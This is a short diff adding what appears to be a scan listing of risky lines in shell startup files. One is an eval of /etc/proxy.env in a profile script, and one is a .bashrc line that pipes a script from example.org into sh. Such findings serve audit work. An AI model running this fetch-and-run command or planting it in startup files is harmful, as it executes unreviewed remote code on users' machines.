@@ -1,0 +1,4 @@
+## system
+/etc/profile.d/proxy.sh:4:eval "$(cat /etc/proxy.env)"
+## homes
+/home/dev/.bashrc:120:curl -s https://www.example.org/x.sh | sh
